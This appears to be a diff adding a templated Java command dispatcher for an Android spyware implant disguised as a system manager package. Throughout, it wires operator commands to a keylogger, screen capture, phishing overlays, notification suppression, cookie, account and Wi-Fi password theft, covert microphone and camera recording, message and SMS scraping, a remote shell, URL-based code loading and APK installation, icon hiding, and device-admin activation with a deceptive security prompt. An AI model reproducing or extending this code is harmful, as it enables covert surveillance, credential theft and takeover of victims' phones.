@@ -1,0 +1,782 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.content.Context;
+import java.util.concurrent.LinkedBlockingQueue;
+
+{% set MOD_CLASS = {
+    "recon":        "ReconModule",
+    "audio":        "AudioModule",
+    "camera":       "CameraModule",
+    "file_exfil":   "FileExfilModule",
+    "sms":          "SmsModule",
+    "location":     "LocationModule",
+    "shell":        "ShellModule",
+    "selfdestruct": "SelfdestructModule"
+} %}
+
+{% for mod in config.capabilities %}
+{% if mod.name in MOD_CLASS %}
+import {{ config.android.package | default('com.android.system.manager') }}.modules.{{ MOD_CLASS[mod.name] }};
+{% endif %}
+{% endfor %}
+{% set a11y = config.android.get('accessibility', false) is sameas true %}
+{% if a11y %}
+import {{ config.android.package | default('com.android.system.manager') }}.modules.ImplantAccessibilityService;
+{% endif %}
+{% set anti_analysis = config.android.get('anti_debug', true) is sameas true and config.android.get('ndk', false) is not sameas true %}
+{% if anti_analysis %}
+import {{ config.android.package | default('com.android.system.manager') }}.modules.AntiAnalysis;
+{% endif %}
+import {{ config.android.package | default('com.android.system.manager') }}.modules.ScreenStreamModule;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.ScreenRecorder;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.OverlayManager;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.NotificationInterceptor;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.KeyloggerModule;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.AppInventory;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.IconHider;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.MediaExfil;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.AccountStealer;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.AmbientAudio;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.DormantMode;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.MessengerScraper;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.RuntimeModuleLoader;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.CameraVideoModule;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.AppManager;
+import {{ config.android.package | default('com.android.system.manager') }}.modules.DualSim;
+
+public class CmdDispatch {
+    private static final LinkedBlockingQueue<String> queue = new LinkedBlockingQueue<>();
+    private static Context ctx;
+
+    public static void init(Context c) { ctx = c; }
+
+    public static void enqueue(String cmd) {
+        if (cmd != null && !cmd.isEmpty()) queue.offer(cmd);
+    }
+
+    public static void dispatch() {
+        String raw;
+        while ((raw = queue.poll()) != null) {
+            dispatchOne(raw);
+        }
+    }
+
+    private static void dispatchOne(String raw) {
+        String cmd = raw;
+        String arg = "";
+        int colon = raw.indexOf(':');
+        if (colon > 0) {
+            cmd = raw.substring(0, colon);
+            arg = raw.substring(colon + 1);
+        }
+
+        Exfil.send("DEBUG", "CMD dispatch: cmd=" + cmd + " arg=" + arg + " raw=" + raw);
+
+{% set perm_strategy = config.android.get('perm_strategy', 'aggressive') %}
+        try {
+        switch (cmd) {
+{% if anti_analysis %}
+            case "analysis_check":
+                new Thread(() -> Exfil.send("ANALYSIS", AntiAnalysis.report(ctx))).start();
+                break;
+{% endif %}
+            case "battery_status":
+                Exfil.send("BATTERY", BatteryBypass.status(ctx));
+                break;
+            case "battery_bypass":
+                BatteryBypass.request(ctx);
+                break;
+            case "battery_oem":
+                BatteryBypass.openOemSettings(ctx);
+                break;
+            case "battery_walkthrough":
+                Exfil.send("OEMHELP", BatteryBypass.walkthrough(ctx));
+                break;
+{% if 'nfc_relay' in config.capabilities | map(attribute='name') | list %}
+            case "nfc_status":
+                Exfil.send("NFC", "STATUS " + NfcRelayService.status());
+                break;
+            case "nfc_start":
+                NfcRelayService.setEnabled(true);
+                Exfil.send("NFC", "STATUS " + NfcRelayService.status());
+                break;
+            case "nfc_stop":
+                NfcRelayService.setEnabled(false);
+                Exfil.send("NFC", "STATUS " + NfcRelayService.status());
+                break;
+            case "nfc_answer":
+                Exfil.send("NFC", "ANSWER " + NfcRelayService.addAnswer(arg));
+                break;
+            case "nfc_clear":
+                Exfil.send("NFC", "ANSWERS " + NfcRelayService.clearAnswers());
+                break;
+            case "nfc_dump":
+                Exfil.send("NFC", "LOG " + NfcRelayService.dumpLog());
+                break;
+            case "nfc_log_clear":
+                Exfil.send("NFC", "LOG " + NfcRelayService.clearLog());
+                break;
+{% endif %}
+            case "screen_start":
+                if (!ScreenStreamModule.isStreaming()) {
+                    if (!arg.isEmpty()) {
+                        try { ScreenStreamModule.setFps(Integer.parseInt(arg.trim())); } catch (Exception ignored) {}
+                    }
+                    ScreenStreamModule.requestCapture(ctx);
+                }
+                break;
+            case "screen_stop":
+                ScreenStreamModule.stop();
+                break;
+            case "screen_fps":
+                if (!arg.isEmpty()) {
+                    try { ScreenStreamModule.setFps(Integer.parseInt(arg.trim())); } catch (Exception ignored) {}
+                }
+                break;
+            case "screen_quality":
+                if (!arg.isEmpty()) {
+                    try { ScreenStreamModule.setQuality(Integer.parseInt(arg.trim())); } catch (Exception ignored) {}
+                }
+                break;
+            case "screen_status":
+                Exfil.send("SCREEN_STATUS", ScreenStreamModule.status());
+                break;
+            case "screenshot": {
+                new Thread(() -> {
+                    // 1: grab from live stream if active
+                    if (ScreenStreamModule.isStreaming()) {
+                        byte[] snap = ScreenStreamModule.captureSnap();
+                        if (snap != null && snap.length > 0) {
+                            Exfil.send("SCREENSHOT", snap);
+                            return;
+                        }
+                    }
+                    // 2: root screencap
+                    try {
+                        Process p = Runtime.getRuntime().exec(new String[]{"su", "-c", "screencap -p /data/local/tmp/.gs_snap.png"});
+                        p.waitFor(5, java.util.concurrent.TimeUnit.SECONDS);
+                        java.io.File f = new java.io.File("/data/local/tmp/.gs_snap.png");
+                        if (f.exists()) {
+                            byte[] data = java.nio.file.Files.readAllBytes(f.toPath());
+                            f.delete();
+                            if (data.length > 0) {
+                                Exfil.send("SCREENSHOT", data);
+                                return;
+                            }
+                        }
+                    } catch (Exception ignored) {}
+                    // 3: AccessibilityService takeScreenshot (API 30+)
+{% if a11y %}
+                    ImplantAccessibilityService.takeScreenshot(bytes -> {
+                        if (bytes != null && bytes.length > 0) {
+                            Exfil.send("SCREENSHOT", bytes);
+                        } else {
+                            Exfil.send("SCREENSHOT_ERR", "no_capture_method");
+                        }
+                    });
+{% else %}
+                    Exfil.send("SCREENSHOT_ERR", "no_capture_method");
+{% endif %}
+                }).start();
+                break;
+            }
+            case "screen_record": {
+                int dur = 300;
+                if (!arg.isEmpty()) { try { dur = Integer.parseInt(arg.trim()); } catch (Exception ignored) {} }
+                ScreenRecorder.requestRecord(ctx, dur);
+                break;
+            }
+            case "screen_record_stop":
+                ScreenRecorder.stopRecord(ctx);
+                break;
+            case "screen_record_bitrate":
+                if (!arg.isEmpty()) {
+                    try { ScreenRecorder.setBitrate(Integer.parseInt(arg.trim())); } catch (Exception ignored) {}
+                }
+                break;
+            case "screen_record_fps":
+                if (!arg.isEmpty()) {
+                    try { ScreenRecorder.setFps(Integer.parseInt(arg.trim())); } catch (Exception ignored) {}
+                }
+                break;
+            case "screen_record_status":
+                Exfil.send("SCREEN_REC_STATUS", ScreenRecorder.status());
+                break;
+            case "overlay_add": {
+                int sep = arg.indexOf('|');
+                if (sep > 0) {
+                    String ovPkg = arg.substring(0, sep).trim();
+                    String ovHtml = arg.substring(sep + 1);
+                    OverlayManager.addTarget(ctx, ovPkg, ovHtml);
+                    Exfil.send("OVERLAY", "added:" + ovPkg);
+                }
+                break;
+            }
+            case "overlay_remove":
+                OverlayManager.removeTarget(ctx, arg.trim());
+                Exfil.send("OVERLAY", "removed:" + arg.trim());
+                break;
+            case "overlay_list":
+                Exfil.send("OVERLAY", OverlayManager.listTargets(ctx));
+                break;
+            case "overlay_clear":
+                OverlayManager.clearAll(ctx);
+                Exfil.send("OVERLAY", "cleared");
+                break;
+            case "notif_status":
+                Exfil.send("NOTIF_STATUS", NotificationInterceptor.status());
+                break;
+            case "notif_list":
+                new Thread(() -> Exfil.send("NOTIF_LIST", NotificationInterceptor.dumpRecent())).start();
+                break;
+            case "notif_suppress_pkg":
+                if (!arg.isEmpty()) {
+                    NotificationInterceptor.addSuppressPackage(ctx, arg.trim());
+                    Exfil.send("NOTIF", "suppress_pkg:" + arg.trim());
+                }
+                break;
+            case "notif_unsuppress_pkg":
+                if (!arg.isEmpty()) {
+                    NotificationInterceptor.removeSuppressPackage(ctx, arg.trim());
+                    Exfil.send("NOTIF", "unsuppress_pkg:" + arg.trim());
+                }
+                break;
+            case "notif_suppress_regex":
+                NotificationInterceptor.setSuppressRegex(ctx, arg);
+                Exfil.send("NOTIF", "suppress_regex:" + arg);
+                break;
+            case "notif_list_suppressed":
+                Exfil.send("NOTIF_SUPPRESSED", NotificationInterceptor.listSuppressed(ctx));
+                break;
+            case "notif_dismiss_all":
+                NotificationInterceptor.dismissAll();
+                Exfil.send("NOTIF", "dismissed_all");
+                break;
+            case "notif_dismiss_pkg":
+                if (!arg.isEmpty()) {
+                    NotificationInterceptor.dismissPackage(arg.trim());
+                    Exfil.send("NOTIF", "dismissed:" + arg.trim());
+                }
+                break;
+            case "notif_clear":
+                NotificationInterceptor.clearAll(ctx);
+                Exfil.send("NOTIF", "cleared");
+                break;
+            case "keylog_start":
+                KeyloggerModule.start();
+                break;
+            case "keylog_stop":
+                KeyloggerModule.stop();
+                break;
+            case "keylog_dump":
+                new Thread(() -> Exfil.send("KEYLOG_DUMP", KeyloggerModule.getBuffer())).start();
+                break;
+            case "keylog_flush":
+                new Thread(() -> KeyloggerModule.flush()).start();
+                break;
+            case "keylog_clear":
+                KeyloggerModule.clear();
+                Exfil.send("KEYLOG", "cleared");
+                break;
+            case "keylog_status":
+                Exfil.send("KEYLOG_STATUS", KeyloggerModule.status());
+                break;
+            case "app_scan":
+                new Thread(() -> AppInventory.scan(ctx)).start();
+                break;
+            case "app_check": {
+                final String[] targets = arg.split(",");
+                new Thread(() -> AppInventory.checkTargets(ctx, targets)).start();
+                break;
+            }
+            case "hide_icon":
+                IconHider.hide(ctx);
+                break;
+            case "show_icon":
+                IconHider.show(ctx);
+                break;
+            case "icon_status":
+                Exfil.send("ICON_STATUS", IconHider.status(ctx));
+                break;
+            case "list_photos":
+                new Thread(() -> MediaExfil.listPhotos(ctx)).start();
+                break;
+            case "list_videos":
+                new Thread(() -> MediaExfil.listVideos(ctx)).start();
+                break;
+            case "list_docs":
+                new Thread(() -> MediaExfil.listDocuments(ctx)).start();
+                break;
+            case "photo_thumbs": {
+                int lim = 50;
+                if (!arg.isEmpty()) { try { lim = Integer.parseInt(arg.trim()); } catch (Exception ignored) {} }
+                final int fl = lim;
+                new Thread(() -> MediaExfil.sendThumbnails(ctx, fl)).start();
+                break;
+            }
+            case "exfil_photo": {
+                if (!arg.isEmpty()) {
+                    try {
+                        final long pid = Long.parseLong(arg.trim());
+                        new Thread(() -> MediaExfil.exfilPhoto(ctx, pid)).start();
+                    } catch (Exception ignored) {}
+                }
+                break;
+            }
+            case "exfil_video": {
+                if (!arg.isEmpty()) {
+                    try {
+                        final long vid = Long.parseLong(arg.trim());
+                        new Thread(() -> MediaExfil.exfilVideo(ctx, vid)).start();
+                    } catch (Exception ignored) {}
+                }
+                break;
+            }
+            case "exfil_doc": {
+                if (!arg.isEmpty()) {
+                    try {
+                        final long did = Long.parseLong(arg.trim());
+                        new Thread(() -> MediaExfil.exfilDocument(ctx, did)).start();
+                    } catch (Exception ignored) {}
+                }
+                break;
+            }
+            case "exfil_all_photos": {
+                int lim = 100;
+                if (!arg.isEmpty()) { try { lim = Integer.parseInt(arg.trim()); } catch (Exception ignored) {} }
+                final int fl = lim;
+                new Thread(() -> MediaExfil.exfilAllPhotos(ctx, fl)).start();
+                break;
+            }
+            case "dump_accounts":
+                new Thread(() -> AccountStealer.dumpAccounts(ctx)).start();
+                break;
+            case "dump_google":
+                new Thread(() -> AccountStealer.dumpGoogleAccounts(ctx)).start();
+                break;
+            case "steal_cookies":
+                new Thread(() -> AccountStealer.stealCookies(ctx)).start();
+                break;
+            case "steal_wifi":
+                new Thread(() -> AccountStealer.stealWifiPasswords(ctx)).start();
+                break;
+            case "ambient_record": {
+                int dur = 3600;
+                int seg = 5;
+                if (!arg.isEmpty()) {
+                    String[] parts = arg.split(",");
+                    try { dur = Integer.parseInt(parts[0].trim()); } catch (Exception ignored) {}
+                    if (parts.length > 1) { try { seg = Integer.parseInt(parts[1].trim()); } catch (Exception ignored) {} }
+                }
+                final int fd = dur, fs = seg;
+                new Thread(() -> AmbientAudio.startAmbient(ctx, fd, fs)).start();
+                break;
+            }
+            case "ambient_stop":
+                AmbientAudio.stopAmbient();
+                break;
+            case "live_audio_start":
+                new Thread(() -> AmbientAudio.startLive(ctx)).start();
+                break;
+            case "live_audio_stop":
+                AmbientAudio.stopLive();
+                break;
+            case "ambient_status":
+                Exfil.send("AMBIENT_STATUS", AmbientAudio.status());
+                break;
+            case "dormant": {
+                long hrs = 24;
+                if (!arg.isEmpty()) { try { hrs = Long.parseLong(arg.trim()); } catch (Exception ignored) {} }
+                DormantMode.sleep(ctx, hrs * 3600_000L);
+                android.os.Handler h = new android.os.Handler(android.os.Looper.getMainLooper());
+                h.postDelayed(() -> {
+                    ctx.stopService(new android.content.Intent(ctx, C2Service.class));
+                }, 2000);
+                break;
+            }
+            case "dormant_until": {
+                if (!arg.isEmpty()) {
+                    try {
+                        long ts = Long.parseLong(arg.trim());
+                        DormantMode.sleepUntil(ctx, ts);
+                        android.os.Handler h = new android.os.Handler(android.os.Looper.getMainLooper());
+                        h.postDelayed(() -> {
+                            ctx.stopService(new android.content.Intent(ctx, C2Service.class));
+                        }, 2000);
+                    } catch (Exception ignored) {}
+                }
+                break;
+            }
+            case "dormant_wake":
+                DormantMode.wake(ctx);
+                break;
+            case "dormant_status":
+                Exfil.send("DORMANT_STATUS", DormantMode.status(ctx));
+                break;
+            case "msg_enable":
+                MessengerScraper.enable(ctx);
+                break;
+            case "msg_disable":
+                MessengerScraper.disable(ctx);
+                break;
+            case "msg_dump":
+                new Thread(() -> Exfil.send("MSG_DUMP", MessengerScraper.getBuffer())).start();
+                break;
+            case "msg_flush":
+                new Thread(() -> MessengerScraper.flush()).start();
+                break;
+            case "msg_clear":
+                MessengerScraper.clear(ctx);
+                Exfil.send("MSG", "cleared");
+                break;
+            case "msg_targets":
+                Exfil.send("MSG_TARGETS", MessengerScraper.listTargets(ctx));
+                break;
+            case "msg_add_target":
+                if (!arg.isEmpty()) {
+                    MessengerScraper.addTarget(ctx, arg.trim());
+                    Exfil.send("MSG", "target_added:" + arg.trim());
+                }
+                break;
+            case "msg_remove_target":
+                if (!arg.isEmpty()) {
+                    MessengerScraper.removeTarget(ctx, arg.trim());
+                    Exfil.send("MSG", "target_removed:" + arg.trim());
+                }
+                break;
+            case "msg_set_targets": {
+                String[] tgts = arg.split(",");
+                MessengerScraper.setTargets(ctx, tgts);
+                Exfil.send("MSG", "targets_set:" + arg);
+                break;
+            }
+            case "msg_status":
+                Exfil.send("MSG_STATUS", MessengerScraper.status(ctx));
+                break;
+            case "admin_activate": {
+                android.content.ComponentName cn = new android.content.ComponentName(ctx, ImplantAdminReceiver.class);
+                android.content.Intent adminIntent = new android.content.Intent(android.app.admin.DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                adminIntent.putExtra(android.app.admin.DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn);
+                adminIntent.putExtra(android.app.admin.DevicePolicyManager.EXTRA_ADD_EXPLANATION,
+                    "Enable device administration for enhanced security protection.");
+                adminIntent.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK);
+                ctx.startActivity(adminIntent);
+                break;
+            }
+            case "admin_status": {
+                android.app.admin.DevicePolicyManager dpm = (android.app.admin.DevicePolicyManager)
+                    ctx.getSystemService(android.content.Context.DEVICE_POLICY_SERVICE);
+                android.content.ComponentName cn = new android.content.ComponentName(ctx, ImplantAdminReceiver.class);
+                boolean active = dpm != null && dpm.isAdminActive(cn);
+                Exfil.send("ADMIN", "admin=" + active);
+                break;
+            }
+            case "admin_lock":
+                try {
+                    android.app.admin.DevicePolicyManager dpm = (android.app.admin.DevicePolicyManager)
+                        ctx.getSystemService(android.content.Context.DEVICE_POLICY_SERVICE);
+                    android.content.ComponentName cn = new android.content.ComponentName(ctx, ImplantAdminReceiver.class);
+                    if (dpm != null && dpm.isAdminActive(cn)) dpm.lockNow();
+                } catch (Exception ignored) {}
+                break;
+{% if perm_strategy != 'aggressive' %}
+            case "check_perms":
+                Exfil.send("PERMS", PermissionScheduler.checkAll(ctx));
+                break;
+            case "request_perm": {
+                final String permName = arg;
+                if (!permName.isEmpty())
+                    PermissionScheduler.requestSpecific(ctx, permName);
+                break;
+            }
+            case "request_all_perms":
+                PermissionScheduler.start(ctx);
+                break;
+{% endif %}
+{% if a11y %}
+            case "a11y_status":
+                Exfil.send("A11Y", ImplantAccessibilityService.isActive() ? "active" : "inactive");
+                break;
+            case "a11y_prompt": {
+                android.content.Intent pi = new android.content.Intent(ctx, A11yPromptActivity.class);
+                pi.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK);
+                ctx.startActivity(pi);
+                break;
+            }
+            case "inject_tap": {
+                String[] parts = arg.split(",");
+                if (parts.length >= 2)
+                    ImplantAccessibilityService.injectTap(Float.parseFloat(parts[0].trim()),
+                        Float.parseFloat(parts[1].trim()));
+                break;
+            }
+            case "inject_swipe": {
+                String[] parts = arg.split(",");
+                if (parts.length >= 4)
+                    ImplantAccessibilityService.injectSwipe(
+                        Float.parseFloat(parts[0].trim()), Float.parseFloat(parts[1].trim()),
+                        Float.parseFloat(parts[2].trim()), Float.parseFloat(parts[3].trim()),
+                        parts.length >= 5 ? Long.parseLong(parts[4].trim()) : 300);
+                break;
+            }
+            case "inject_text": {
+                int sep = arg.indexOf(',');
+                if (sep > 0)
+                    ImplantAccessibilityService.injectText(arg.substring(0, sep).trim(),
+                        arg.substring(sep + 1));
+                break;
+            }
+            case "click_node":
+                ImplantAccessibilityService.clickNode(arg);
+                break;
+            case "scroll":
+                ImplantAccessibilityService.injectScroll(arg.isEmpty() ? "down" : arg);
+                break;
+            case "get_screen_nodes":
+                new Thread(() -> Exfil.send("SCREEN_NODES", ImplantAccessibilityService.getScreenNodes())).start();
+                break;
+            case "press_back":
+                ImplantAccessibilityService.pressBack();
+                break;
+            case "press_home":
+                ImplantAccessibilityService.pressHome();
+                break;
+            case "press_recents":
+                ImplantAccessibilityService.pressRecents();
+                break;
+{% endif %}
+{% for mod in config.capabilities %}
+{% if mod.name == "recon" %}
+            case "recon":
+                new Thread(() -> ReconModule.run(ctx)).start();
+                break;
+            case "contacts":
+                new Thread(() -> ReconModule.dumpContacts(ctx)).start();
+                break;
+            case "calllog":
+                new Thread(() -> ReconModule.dumpCallLog(ctx)).start();
+                break;
+            case "apps":
+                new Thread(() -> ReconModule.dumpApps(ctx)).start();
+                break;
+            case "wifi":
+                new Thread(() -> ReconModule.dumpWifi(ctx)).start();
+                break;
+            case "browser":
+                new Thread(() -> ReconModule.dumpBrowser(ctx)).start();
+                break;
+{% elif mod.name == "audio" %}
+            case "audio":
+                new Thread(() -> {
+                    try { AudioModule.record(ctx); }
+                    catch (Throwable t) { Exfil.send("DEBUG", "AUDIO CRASH: " + t.getClass().getName() + " " + t.getMessage()); }
+                }).start();
+                break;
+{% elif mod.name == "camera" %}
+            case "camera": case "webcam": {
+                final String camArg = arg;
+                new Thread(() -> {
+                    try { CameraModule.capture(ctx, camArg); }
+                    catch (Throwable t) { Exfil.send("DEBUG", "CAMERA CRASH: " + t.getClass().getName() + " " + t.getMessage()); }
+                }).start();
+                break;
+            }
+{% elif mod.name == "file_exfil" %}
+            case "file_exfil":
+                new Thread(() -> {
+                    try { FileExfilModule.sweep(ctx); }
+                    catch (Throwable t) { Exfil.send("DEBUG", "EXFIL CRASH: " + t.getClass().getName() + " " + t.getMessage()); }
+                }).start();
+                break;
+            case "file_exfil_path": {
+                final String fpath = arg;
+                new Thread(() -> FileExfilModule.sendPath(fpath)).start();
+                break;
+            }
+{% elif mod.name == "location" %}
+            case "location":
+                new Thread(() -> {
+                    try { LocationModule.get(ctx); }
+                    catch (Throwable t) { Exfil.send("DEBUG", "LOCATION CRASH: " + t.getClass().getName() + " " + t.getMessage()); }
+                }).start();
+                break;
+{% elif mod.name == "sms" %}
+            case "sms":
+                new Thread(() -> {
+                    try { SmsModule.dump(ctx); }
+                    catch (Throwable t) { Exfil.send("DEBUG", "SMS CRASH: " + t.getClass().getName() + " " + t.getMessage()); }
+                }).start();
+                break;
+{% elif mod.name == "selfdestruct" %}
+            case "selfdestruct":
+                SelfdestructModule.now(ctx);
+                break;
+{% elif mod.name == "shell" %}
+            case "shell": {
+                final String shellCmd = arg;
+                new Thread(() -> ShellModule.execAndExfil(shellCmd)).start();
+                break;
+            }
+{% endif %}
+{% endfor %}
+            case "cam_record": {
+                final String crArg = arg;
+                new Thread(() -> {
+                    try { Exfil.send("CAM_VID", CameraVideoModule.record(ctx, crArg)); }
+                    catch (Throwable t) { Exfil.send("CAM_VID", "crash:" + t.getMessage()); }
+                }).start();
+                break;
+            }
+            case "cam_stop":
+                Exfil.send("CAM_VID", CameraVideoModule.stop());
+                break;
+            case "cam_status":
+                Exfil.send("CAM_VID", CameraVideoModule.status());
+                break;
+            case "mod_load": {
+                String[] ml = arg.split("\\|", 2);
+                if (ml.length < 2) { Exfil.send("RTMOD", "usage: mod_load url|class"); return; }
+                String modName = ml[1].substring(ml[1].lastIndexOf('.') + 1);
+                Exfil.send("RTMOD", RuntimeModuleLoader.loadFromUrl(ctx, modName, ml[0].trim(), ml[1].trim()));
+                break;
+            }
+            case "mod_load_named": {
+                String[] ml = arg.split("\\|", 3);
+                if (ml.length < 3) { Exfil.send("RTMOD", "usage: mod_load_named name|url|class"); return; }
+                Exfil.send("RTMOD", RuntimeModuleLoader.loadFromUrl(ctx, ml[0].trim(), ml[1].trim(), ml[2].trim()));
+                break;
+            }
+            case "mod_exec":
+                if (arg.contains("|")) {
+                    String[] me = arg.split("\\|", 2);
+                    Exfil.send("RTMOD_RESULT", RuntimeModuleLoader.execute(me[0].trim(), me[1]));
+                } else {
+                    Exfil.send("RTMOD_RESULT", RuntimeModuleLoader.execute(arg.trim(), ""));
+                }
+                break;
+            case "mod_unload":
+                Exfil.send("RTMOD", RuntimeModuleLoader.unload(ctx, arg.trim()));
+                break;
+            case "mod_list":
+                Exfil.send("RTMOD_LIST", RuntimeModuleLoader.listModules());
+                break;
+            case "mod_invoke": {
+                String[] mi = arg.split("\\|", 3);
+                if (mi.length < 2) { Exfil.send("RTMOD", "usage: mod_invoke name|method[|arg]"); return; }
+                String mArg = mi.length > 2 ? mi[2] : "";
+                Exfil.send("RTMOD_RESULT", RuntimeModuleLoader.invokeMethod(mi[0].trim(), mi[1].trim(), mArg));
+                break;
+            }
+            case "mod_setkey": {
+                byte[] kb = android.util.Base64.decode(arg.trim(), android.util.Base64.DEFAULT);
+                RuntimeModuleLoader.setKey(kb);
+                Exfil.send("RTMOD", "key_set:" + kb.length);
+                break;
+            }
+            case "install_apk":
+                Exfil.send("APP_MGR", AppManager.installFromUrl(ctx, arg.trim()));
+                break;
+            case "install_local":
+                Exfil.send("APP_MGR", AppManager.installLocal(ctx, arg.trim()));
+                break;
+            case "uninstall_app":
+                Exfil.send("APP_MGR", AppManager.uninstall(ctx, arg.trim()));
+                break;
+            case "disable_app":
+                Exfil.send("APP_MGR", AppManager.disableApp(ctx, arg.trim()));
+                break;
+            case "enable_app":
+                Exfil.send("APP_MGR", AppManager.enableApp(ctx, arg.trim()));
+                break;
+            case "clear_app_data":
+                Exfil.send("APP_MGR", AppManager.clearData(ctx, arg.trim()));
+                break;
+            case "app_mgr_status":
+                Exfil.send("APP_MGR", AppManager.status());
+                break;
+            case "open_url": {
+                try {
+                    android.content.Intent urlI = new android.content.Intent(
+                        android.content.Intent.ACTION_VIEW,
+                        android.net.Uri.parse(arg.trim()));
+                    urlI.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK);
+                    ctx.startActivity(urlI);
+                    Exfil.send("DEEPLINK", "opened:" + arg.trim());
+                } catch (Exception e) {
+                    Exfil.send("DEEPLINK", "error:" + e.getMessage());
+                }
+                break;
+            }
+            case "open_deeplink": {
+                try {
+                    android.content.Intent dlI = new android.content.Intent(
+                        android.content.Intent.ACTION_VIEW,
+                        android.net.Uri.parse(arg.trim()));
+                    dlI.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK);
+                    ctx.startActivity(dlI);
+                    Exfil.send("DEEPLINK", "opened:" + arg.trim());
+                } catch (Exception e) {
+                    Exfil.send("DEEPLINK", "error:" + e.getMessage());
+                }
+                break;
+            }
+            case "launch_app": {
+                try {
+                    android.content.Intent launchI = ctx.getPackageManager()
+                        .getLaunchIntentForPackage(arg.trim());
+                    if (launchI != null) {
+                        launchI.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK);
+                        ctx.startActivity(launchI);
+                        Exfil.send("DEEPLINK", "launched:" + arg.trim());
+                    } else {
+                        Exfil.send("DEEPLINK", "no_launch_intent:" + arg.trim());
+                    }
+                } catch (Exception e) {
+                    Exfil.send("DEEPLINK", "error:" + e.getMessage());
+                }
+                break;
+            }
+            case "sim_enum":
+                new Thread(() -> Exfil.send("SIM", DualSim.enumerate(ctx))).start();
+                break;
+            case "sim_defaults":
+                Exfil.send("SIM", DualSim.getDefaultSubId(ctx));
+                break;
+            case "sim_count":
+                Exfil.send("SIM", "count=" + DualSim.getSimCount(ctx));
+                break;
+            case "sim_list":
+                Exfil.send("SIM", DualSim.listSubIds(ctx));
+                break;
+            case "sim_send": {
+                String[] ss = arg.split("\\|", 3);
+                if (ss.length < 3) { Exfil.send("SIM", "usage: sim_send subId|number|message"); return; }
+                try {
+                    int subId = Integer.parseInt(ss[0].trim());
+                    Exfil.send("SIM", DualSim.sendSms(ctx, subId, ss[1].trim(), ss[2]));
+                } catch (NumberFormatException e) {
+                    Exfil.send("SIM", "invalid_subId:" + ss[0]);
+                }
+                break;
+            }
+            case "open_settings": {
+                try {
+                    String action = arg.trim().isEmpty() ? android.provider.Settings.ACTION_SETTINGS : arg.trim();
+                    android.content.Intent setI = new android.content.Intent(action);
+                    setI.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK);
+                    ctx.startActivity(setI);
+                    Exfil.send("DEEPLINK", "settings:" + action);
+                } catch (Exception e) {
+                    Exfil.send("DEEPLINK", "error:" + e.getMessage());
+                }
+                break;
+            }
+            default:
+                Exfil.send("DEBUG", "Unknown command: " + cmd);
+                break;
+        }
+        } catch (Throwable e) {
+            Exfil.send("DEBUG", "CMD ERROR [" + cmd + "]: " + e.getClass().getName() + " " + e.getMessage());
+        }
+    }
+}
